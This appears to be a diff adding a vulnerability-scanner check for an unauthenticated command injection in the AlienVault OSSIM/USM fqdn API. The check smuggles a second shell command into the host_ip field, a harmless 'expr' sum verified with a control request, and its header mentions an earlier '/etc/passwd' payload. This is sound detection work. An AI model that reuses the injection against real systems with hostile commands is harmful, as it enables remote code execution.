@@ -1,0 +1,106 @@
+# AlienVault OSSIM / USM < 5.3.6 /av/api/1.0/system/local/network/fqdn command injection (no CVE)
+#
+# The fqdn endpoint of the OSSIM / USM API puts the host_ip form field into a shell command without
+# sanitising it, so "<ip>;<command>" runs <command> as the web service user and the command output
+# comes back in the reply.
+#
+# Detection (QoD 97, intrusive: runs one harmless command on the sensor):
+#   POST /av/api/1.0/system/local/network/fqdn with host_ip=<target>;expr <A> + <B> where A and B are random
+#   numbers. The command prints their sum, which is not in the request, so only a server that ran the command
+#   returns it. Nothing is written or changed.
+# Second request: host_ip=<target>;expr <A> + <C> (sent first) must return its own sum A+C and must not
+#   carry the first sum, so a server that returns fixed or echoed numbers is not reported.
+#
+# Ported from OpenVAS/Greenbone NASL 2017/gb_alienvault_ossim_usm_5.3.6.nasl (GPL-2.0-only);
+# improvement: an arithmetic result replaces "cat /etc/passwd" (nothing sensitive is read), plus a control.
+uid: 29d2afba-60ef-4280-8bb9-f00ae80c0784
+name: "AlienVault OSSIM / USM before 5.3.6 fqdn API remote command execution"
+description: |
+  The network FQDN function of the API of AlienVault OSSIM and USM before 5.3.6 builds a shell command from
+  the host_ip field without sanitising it, which lets an unauthenticated attacker run commands on the
+  system.
+
+  This check posts host_ip carrying a semicolon and an expr command that adds two random numbers to
+  /av/api/1.0/system/local/network/fqdn, and reports the system when the reply holds the sum, which is not in
+  the request. A second request that adds a different number must return its own sum, not the first one. The command only
+  prints a number; nothing is written or changed.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [alienvault, ossim, usm, rce, command-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.alienvault.com/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let c = rand_int(100000, 999999);
+      #{ a: a, b: b, c: c, sum: a + b, other: a + c }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: init-exec
+    action: set_var
+    var_name: exec
+    var_value: {status: 0, body: null}
+
+  - id: control
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/av/api/1.0/system/local/network/fqdn"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "host_ip={{target_host}};expr+{{rnd.a}}+%2B+{{rnd.c}}"
+    store_as: ctl
+
+  - id: exec
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/av/api/1.0/system/local/network/fqdn"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    condition: 'ctl.status > 0 && type_of(ctl.body) == "string" && stridx(ctl.body, "" + rnd.sum) < 0'
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "host_ip={{target_host}};expr+{{rnd.a}}+%2B+{{rnd.b}}"
+    store_as: exec
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(exec.body) == "string" { exec.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: stridx(b, "" + rnd.sum) >= 0 && stridx(c, "" + rnd.other) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "AlienVault OSSIM / USM fqdn API command execution"
+        description: "The fqdn API call ran a command injected through host_ip: the reply carried the result of adding two random numbers, which was not in the request."
+        remediation: "Upgrade AlienVault OSSIM / USM to version 5.3.6 or later and do not expose the API to untrusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST /av/api/1.0/system/local/network/fqdn with host_ip=<target>;expr <A> + <B> returned the sum {{rnd.sum}}"
+      stop: true
